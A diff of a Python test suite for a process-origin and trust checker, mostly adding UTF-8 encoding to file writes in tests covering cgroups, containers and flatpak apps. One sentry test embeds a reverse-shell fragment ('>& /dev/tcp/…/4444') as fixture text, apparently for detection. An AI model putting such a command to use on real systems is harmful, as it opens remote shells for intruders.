@@ -107,24 +107,28 @@ def folder(tmp_path, monkeypatch):
         return {path: known.get(path, Origin("unknown", path)) for path in paths}
 
     monkeypatch.setattr("michel.origin.find", find)
-    (tmp_path / "cgroup").write_text("0::/user.slice/app.scope\n")
+    (tmp_path / "cgroup").write_text("0::/user.slice/app.scope\n", encoding="utf-8")
     return tmp_path
 
 
 def test_unreadable_program_is_only_half_trusted(folder):
     assert _origin(folder, ["/usr/bin/outil"], "").kind == "declared"
     assert _origin(folder, ["nginx: master"], "").unknown
-    (folder / "cgroup").write_text("0::/system.slice/docker-12ab.scope\n")
+    (folder / "cgroup").write_text(
+        "0::/system.slice/docker-12ab.scope\n", encoding="utf-8"
+    )
     assert _origin(folder, ["nginx: master"], "").unknown
-    (folder / "cgroup").write_text("0::/system.slice/cups.service\n")
+    (folder / "cgroup").write_text("0::/system.slice/cups.service\n", encoding="utf-8")
     assert _origin(folder, ["cupsd"], "") == Origin("service", "cups")
 
 
 def test_same_path_in_a_container_is_not_the_same_file(folder):
-    (folder / "exe").write_text("autre fichier que /usr/bin/outil")
+    (folder / "exe").write_text("autre fichier que /usr/bin/outil", encoding="utf-8")
     assert _origin(folder, ["outil"], "/usr/bin/outil").unknown
     (folder / "root").mkdir()
-    (folder / "root/.flatpak-info").write_text("[Application]\nname=org.outil\n")
+    (folder / "root/.flatpak-info").write_text(
+        "[Application]\nname=org.outil\n", encoding="utf-8"
+    )
     assert _origin(folder, ["outil"], "/usr/bin/outil") == Origin(
         "flatpak", "org.outil"
     )
@@ -137,7 +141,7 @@ def test_updated_program_keeps_part_of_its_trust(folder):
 
 def test_script_counts_more_than_its_interpreter(tmp_path):
     path = tmp_path / "x.py"
-    path.write_text("print('ok', flush=True); input()")
+    path.write_text("print('ok', flush=True); input()", encoding="utf-8")
     pipe = subprocess.PIPE
     command = [sys.executable, "x.py"]
     with subprocess.Popen(command, cwd=tmp_path, stdin=pipe, stdout=pipe) as process:
@@ -153,7 +157,7 @@ def test_sentry_reports_existing_then_new_only_once(tmp_path):
         path = tmp_path / text
         # « /tmp/ » compte ici, où que soit le dossier de test.
         code = f"# {text} >& /dev/tcp/203.0.113.5/4444\nprint(flush=True); input()"
-        path.write_text(code)
+        path.write_text(code, encoding="utf-8")
         process = subprocess.Popen(
             [sys.executable, "-c", code], stdin=subprocess.PIPE, stdout=subprocess.PIPE
         )
